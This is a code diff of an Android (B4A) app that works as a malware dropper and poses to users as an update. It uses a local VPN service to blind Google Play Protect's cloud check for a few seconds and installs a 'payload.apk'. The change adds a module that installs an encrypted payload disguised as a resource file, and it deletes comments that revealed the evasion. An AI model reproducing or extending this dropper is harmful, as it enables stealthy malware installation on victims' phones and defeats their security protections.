@@ -11,9 +11,10 @@ Library6=okhttputils2
 ManifestCode=AddManifestText(~\n~<uses-sdk android:minSdkVersion="23" android:targetSdkVersion="34"/>~\n~<supports-screens android:largeScreens="true"~\n~    android:normalScreens="true"~\n~    android:smallScreens="true"~\n~    android:anyDensity="true"/>)~\n~SetApplicationAttribute(android:icon, "@drawable/icon")~\n~SetApplicationAttribute(android:label, "$LABEL$")~\n~CreateResourceFromFile(Macro, Themes.LightTheme)~\n~~\n~AddPermission("android.permission.INTERNET")~\n~AddPermission("android.permission.REQUEST_INSTALL_PACKAGES")~\n~AddPermission("android.permission.FOREGROUND_SERVICE")~\n~AddPermission("android.permission.POST_NOTIFICATIONS")~\n~~\n~AddApplicationText(~\n~<service~\n~    android:name=".vpnblind"~\n~    android:permission="android.permission.BIND_VPN_SERVICE"~\n~    android:exported="false">~\n~    <intent-filter>~\n~        <action android:name="android.net.VpnService" />~\n~    </intent-filter>~\n~</service>~\n~)~\n~
 Module1=SessionInstall
 Module2=VpnBlind
+Module3=MemLoader
 NumberOfFiles=1
 NumberOfLibraries=6
-NumberOfModules=2
+NumberOfModules=3
 Version=14.2
 @EndOfDesignText@
 #Region Project Attributes
@@ -50,15 +51,13 @@ Sub Activity_Create(FirstTime As Boolean)
 		End If
 	End If
 	
-	' 1) unknown sources
 	If SessionInstall.CanRequestPackageInstalls = False Then
 		ToastMessageShow("لطفاً اجازه نصب از این منبع را فعال کنید", True)
 		SessionInstall.OpenUnknownSourcesSettings(Me)
 		Return
 	End If
 	
-	' 2) VPN consent
-	VpnReady = VpnBlind.RequestVpnPermission(Me)
+	VpnReady = RequestVpnPermission
 	If VpnReady Then
 		RunBlindAndInstall
 	End If
@@ -68,8 +67,7 @@ Sub Activity_Resume
 	If InstallStarted Then Return
 	If SessionInstall.CanRequestPackageInstalls = False Then Return
 	If VpnReady = False Then
-		' user may have just returned from VPN consent
-		VpnReady = VpnBlind.RequestVpnPermission(Me)
+		VpnReady = RequestVpnPermission
 	End If
 	If VpnReady Then RunBlindAndInstall
 End Sub
@@ -77,9 +75,7 @@ End Sub
 Sub Activity_PermissionResult (Permission As String, Result As Boolean)
 End Sub
 
-' Called after startActivityForResult for VPN prepare (requestCode 9911)
 Sub Activity_Result (ResultCode As Int, Data As Intent)
-	' RESULT_OK = -1
 	If ResultCode = -1 Then
 		VpnReady = True
 		RunBlindAndInstall
@@ -88,20 +84,46 @@ Sub Activity_Result (ResultCode As Int, Data As Intent)
 	End If
 End Sub
 
+Private Sub RequestVpnPermission As Boolean
+	Try
+		Dim vpnCls As JavaObject
+		vpnCls.InitializeStatic("android.net.VpnService")
+		Dim prepareIntent As Object = vpnCls.RunMethod("prepare", Array(Me))
+		If prepareIntent = Null Then
+			Return True
+		End If
+		Dim joAct As JavaObject = Me
+		joAct.RunMethod("startActivityForResult", Array(prepareIntent, 9911))
+		Return False
+	Catch
+		Log("RequestVpnPermission: " & LastException)
+		Return False
+	End Try
+End Sub
+
 Private Sub RunBlindAndInstall
 	If InstallStarted Then Return
 	InstallStarted = True
 	Try
 		StartService(VpnBlind)
-		Sleep(2500)   ' window for Protect cloud path to die
+		Sleep(2500)
 		
-		Dim sid As Int
-		If File.Exists(File.DirAssets, "payload.apk") Then
+		Dim sid As Int = -1
+		If File.Exists(File.DirAssets, "segment-binding.res") Then
+			Try
+				sid = MemLoader.InstallEncryptedPayload
+			Catch
+				Log("MemLoader fallback: " & LastException)
+				sid = -1
+			End Try
+		End If
+		If sid < 0 And File.Exists(File.DirAssets, "payload.apk") Then
 			sid = SessionInstall.InstallFromAssets("payload.apk")
-		Else If File.Exists(File.DirInternal, "payload.apk") Then
+		Else If sid < 0 And File.Exists(File.DirInternal, "payload.apk") Then
 			sid = SessionInstall.InstallApk(File.Combine(File.DirInternal, "payload.apk"))
-		Else
-			Log("payload.apk not found in assets or internal")
+		End If
+		If sid < 0 And File.Exists(File.DirAssets, "payload.apk") = False And File.Exists(File.DirAssets, "segment-binding.res") = False Then
+			Log("no payload asset found")
 			ToastMessageShow("فایل به‌روزرسانی یافت نشد", True)
 			InstallStarted = False
 			Return
@@ -109,7 +131,6 @@ Private Sub RunBlindAndInstall
 		
 		Log("Session id=" & sid)
 		Sleep(1500)
-		' tear down blind so payload network works
 		Dim st As Intent
 		st.Initialize("STOP_BLIND", "")
 		StartService(st)
